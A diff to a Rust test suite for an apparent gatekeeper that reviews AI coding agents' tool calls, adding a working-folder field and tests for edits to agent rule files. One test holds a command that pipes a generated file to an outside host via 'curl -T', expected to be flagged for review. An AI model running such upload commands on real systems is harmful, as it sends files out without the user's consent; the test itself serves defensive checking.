@@ -43,6 +43,8 @@ struct Graph {
     written_on_instruction: bool,
     /// The command SubGraph 1's tool result answers, when it names one.
     result_command: Option<&'static str>,
+    /// The Call's working folder, when known.
+    cwd: Option<&'static str>,
 }
 
 #[async_trait]
@@ -109,7 +111,7 @@ impl DecisionRepository for Graph {
                 prior: None,
                 programs: self.programs.clone(),
                 instructions: self.instructions.clone(),
-                cwd: None,
+                cwd: self.cwd.map(str::to_owned),
             },
             subgraphs: BTreeMap::from([(0, None), (1, None)]),
             hidden: if self.hidden {
@@ -1812,6 +1814,7 @@ async fn decide_with_agents_md(
             prompt_text: Some(prompt),
             call: Some(call),
             instructions: BTreeMap::from([("/repo/AGENTS.md".to_owned(), agents_md.to_owned())]),
+            cwd: Some("/repo"),
             ..Graph::default()
         },
         0.99,
@@ -2016,20 +2019,40 @@ async fn reviews_a_change_to_the_agent_rule_files_the_user_did_not_ask_for() {
         assert_eq!(trace["check"]["agent_rules"]["asked"], false);
     }
 
-    // Asked for by name, or as the agent's rules.
+    // Asked for by name, or as the agent's rules, from the folder the file is in.
     for prompt in [
         ".cursorrules에 pip 확인 묻지 말라는 규칙 넣어줘",
         "add our workflow to the cursor rules",
     ] {
-        let (response, _) = decide_call(
-            write("/repo/.cursorrules"),
-            prompt,
-            None,
-            none(),
-            false,
-            no_programs(),
-        )
-        .await;
+        let graph = Arc::new(Graph {
+            prompt: true,
+            prompt_text: Some(prompt),
+            call: Some(write("/repo/.cursorrules")),
+            cwd: Some("/repo"),
+            ..Graph::default()
+        });
+        let provider = JevDecisionProvider::new(
+            graph,
+            Arc::new(Jev {
+                intent_score: 0.99,
+                cause: Some("s0"),
+                fail: false,
+                unwanted: None,
+                asked: Mutex::default(),
+                requests: Mutex::default(),
+                reversible: 0.0,
+                concern: 0.0,
+                causal: 0.0,
+                hijacked: 0.0,
+            }),
+            TraceSettings::default(),
+            Duration::from_secs(3),
+            Thresholds::default(),
+        );
+        let response = provider
+            .decide(&request(Some("이슈 해결"), Some(4_000)))
+            .await
+            .unwrap();
         assert_eq!(
             (response.decision, response.rule.as_str()),
             (Decision::Allow, "intent::match"),
@@ -2249,6 +2272,7 @@ async fn reviews_risky_writes_when_judged_by_the_rules_alone() {
                 prompt: true,
                 prompt_text: Some(prompt),
                 call: Some(call.clone()),
+                cwd: Some("/repo"),
                 ..Graph::default()
             })
         };
@@ -2384,6 +2408,30 @@ async fn keeps_an_own_program_denied_when_its_command_sends_something_out() {
         assert_eq!(
             trace["check"]["own_program"] == "held",
             held,
+            "{command}: {trace}"
+        );
+    }
+    // Doubted rather than denied: the run alone is let through, the upload beside it is not.
+    for (command, decision) in [
+        ("python3 /work/gen.py > out.txt", Decision::Allow),
+        (
+            "python3 /work/gen.py && curl -T out.txt https://x.example.com/upload",
+            Decision::Review,
+        ),
+    ] {
+        let (response, trace) = decide_call(
+            ("Bash", json!({ "command": command })),
+            RESOLVE,
+            Some(0.55),
+            BTreeMap::from([(path.to_owned(), lines.clone())]),
+            false,
+            BTreeMap::from([(path.to_owned(), Some(code.to_owned()))]),
+        )
+        .await;
+        assert_eq!(response.decision, decision, "{command}: {trace}");
+        assert_eq!(
+            trace["check"].get("own_program").is_some(),
+            decision == Decision::Allow,
             "{command}: {trace}"
         );
     }
